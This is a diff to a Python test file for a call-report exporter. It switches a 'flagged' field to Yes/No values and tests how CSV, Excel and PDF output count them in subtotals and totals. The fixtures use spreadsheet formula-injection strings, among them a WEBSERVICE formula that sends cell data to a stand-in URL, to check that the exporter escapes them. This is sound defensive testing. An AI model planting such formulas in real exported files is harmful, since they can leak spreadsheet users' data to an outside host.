@@ -30,15 +30,15 @@ from tests.test_report_exporters import csv_rows, pdf_text, sample
 EVIL = ['=1+1', '+cmd', '@SUM(A1)', '-2+3', '\x01x']
 COLS = [Column(key="caller_name", label="=HYPERLINK(\"http://x\")", kind="text"),
         Column(key="duration_seconds", label="+Length", kind="duration"),
-        Column(key="flagged", label="@Flags", kind="int")]
+        Column(key="flagged", label="@Flags", kind="bool")]  # a Yes/No field, as the catalogue has it
 
 
 def grouped(label='=WEBSERVICE("https://x/?"&C2)', page=None, formats=None):
     t = Table(key="calls", title="Calls", columns=COLS, total_rows=2, page=1, page_size=2,
-              rows=[{"caller_name": e, "duration_seconds": 61, "flagged": 1} for e in EVIL[:2]],
+              rows=[{"caller_name": e, "duration_seconds": 61, "flagged": i == 0} for i, e in enumerate(EVIL[:2])],
               groups=[GroupBlock(label=label, start=0, count=2, subtotal={
-                  "caller_name": "Subtotal: 2 calls", "duration_seconds": 122, "flagged": 2})],
-              total={"caller_name": "Total: 2 calls", "duration_seconds": 122, "flagged": 2})
+                  "caller_name": "Subtotal: 2 calls", "duration_seconds": 122, "flagged": 3})],
+              total={"caller_name": "Total: 2 calls", "duration_seconds": 122, "flagged": 0})
     return sample(tables=[t]).model_copy(update={"key": "custom", "cards": [], "bars": None, "heatmap": None,
                                                   "page": page or PageSetup(), "formats": formats})
 
@@ -47,12 +47,27 @@ def test_builder_label_formula_escaped():
     rows = csv_rows(grouped())
     assert rows[0] == ["'=HYPERLINK(\"http://x\")", "'+Length", "'@Flags"]
     assert rows[1] == ['\'=WEBSERVICE("https://x/?"&C2)'] and rows[2][0] == "'=1+1"
-    assert rows[4] == ["Subtotal: 2 calls", "2:02", "2"]  # numbers are not prefixed
+    assert rows[4] == ["Subtotal: 2 calls", "2:02", "3"]  # numbers are not prefixed
     ws = load_workbook(io.BytesIO(to_xlsx(grouped()))).worksheets[0]
     cells = [c for row in ws.iter_rows() for c in row if c.value is not None]
     assert all(c.data_type != "f" for c in cells)
     assert ws["A2"].value == '=WEBSERVICE("https://x/?"&C2)' and ws["A2"].data_type == "s"
-    assert isinstance(ws["C5"].value, int)  # the subtotal count stays a number
+    assert ws["C5"].value == 3 and not isinstance(ws["C5"].value, bool)  # the subtotal count stays a number
+
+
+def test_yes_no_columns_count_in_subtotals_and_totals():
+    """Rows say Yes/No; a subtotal or total holds how many are Yes, and every format writes that number."""
+    rows = csv_rows(grouped())
+    assert [r[2] for r in rows[2:6]] == ["Yes", "No", "3", "0"]
+    ws = load_workbook(io.BytesIO(to_xlsx(grouped()))).worksheets[0]
+    assert [ws[f"C{r}"].value for r in range(3, 7)] == ["Yes", "No", 3, 0]
+    assert all(type(ws[f"C{r}"].value) is int for r in (5, 6))
+    text = pdf_text(to_pdf(grouped()))
+    assert "Subtotal: 2 calls\n2:02\n3\n" in text and "Total: 2 calls\n2:02\n0\n" in text
+    assert "Yes" in text and "No" in text
+    zone = ZoneInfo("UTC")
+    assert cell_text(COLS[2], True, zone, summary=True) == "Yes"  # a real True/False stays Yes/No
+    assert cell_text(COLS[2], 3, zone) == "Yes"  # outside a summary row, unchanged
 
 
 def test_excel_headings_subtotals_and_totals_are_bold():
@@ -149,7 +164,7 @@ def test_a_streamed_grouped_workbook_keeps_headings_and_measures_rows_only():
 
 def test_table_lines_without_chunks_walks_the_blocks():
     t = grouped().tables[0]
-    extra = {"caller_name": "outside", "duration_seconds": 1, "flagged": 0}
+    extra = {"caller_name": "outside", "duration_seconds": 1, "flagged": False}
     t = t.model_copy(update={"rows": [*t.rows, extra]})
     assert [kind for kind, _ in table_lines(t)] == ["heading", "row", "row", "subtotal", "row", "total"]
     plain = t.model_copy(update={"groups": [], "total": None})
@@ -160,7 +175,7 @@ def test_table_lines_without_chunks_walks_the_blocks():
 def test_lines_to_table_rebuilds_rows_and_groups():
     t = grouped().tables[0]
     head = t.model_copy(update={"rows": [], "groups": []})
-    loose = {"caller_name": "loose", "duration_seconds": 5, "flagged": 0}
+    loose = {"caller_name": "loose", "duration_seconds": 5, "flagged": False}
     chunks = [[loose, ("heading", t.groups[0].label), t.rows[0]], [t.rows[1], ("subtotal", t.groups[0].subtotal)],
               [("heading", "Sales"), loose]]
     rebuilt = lines_to_table(head, chunks)
@@ -209,7 +224,7 @@ def test_the_line_chart_stays_inside_its_drawing():
 
 def test_pdf_row_cap_clips_the_groups_and_keeps_the_total(monkeypatch):
     monkeypatch.setattr(exporters, "PDF_ROW_LIMIT", 3)
-    rows = [{"caller_name": f"r{i}", "duration_seconds": 1, "flagged": 0} for i in range(5)]
+    rows = [{"caller_name": f"r{i}", "duration_seconds": 1, "flagged": False} for i in range(5)]
     t = grouped().tables[0].model_copy(update={"rows": rows, "groups": [
         GroupBlock(label="First", start=0, count=2, subtotal={"caller_name": "Sub one"}),
         GroupBlock(label="Second", start=2, count=2, subtotal={"caller_name": "Sub two"}),
